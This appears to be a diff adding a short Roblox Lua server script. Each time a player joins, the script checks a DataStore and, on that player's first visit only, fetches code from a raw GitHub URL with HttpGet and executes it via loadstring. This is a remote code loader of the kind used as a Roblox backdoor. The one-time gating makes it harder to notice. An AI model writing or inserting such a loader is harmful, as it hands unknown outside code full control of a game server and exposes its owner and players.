@@ -1,0 +1,16 @@
+local Players = game:GetService("Players")
+local DataStoreService = game:GetService("DataStoreService")
+local oneTimeStore = DataStoreService:GetDataStore("OneTimeScriptStore")
+
+Players.PlayerAdded:Connect(function(player)
+    local success, hasRun = pcall(function()
+        return oneTimeStore:GetAsync(player.UserId)
+    end)
+
+    if success and not hasRun then
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/Code-Creator-cmd/New/refs/heads/main/New"))()
+        pcall(function()
+            oneTimeStore:SetAsync(player.UserId, true)
+        end)
+    end
+end)
